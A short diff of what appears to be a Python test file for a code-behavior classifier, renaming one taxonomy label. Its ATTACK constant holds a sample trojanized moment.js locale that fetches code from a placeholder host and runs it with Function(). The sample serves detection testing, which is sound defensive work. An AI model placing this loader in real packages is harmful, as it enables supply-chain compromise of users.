@@ -9,7 +9,7 @@ import tempfile
 ROOT = Path(__file__).resolve().parents[2]
 LOCALE = "objectives/supply-chain/trojanized/locale::"
 HEADER = "micro-behaviors/communications/http/header/connection::proxy-connection-header-text"
-LABEL = "metadata/lang/source/literal/string/label::bracketed-"
+LABEL = "metadata/lang/source/literal/string/property::bracketed-"
 OLD_LABEL = "objectives/exfiltration/http/upload::native-elf-account-file-path"
 ATTACK = '''moment.defineLocale("en", {months: ["January"]});
 fetch("https://updates.example.invalid/code").then(r=>r.text()).then(code=>Function(code)());
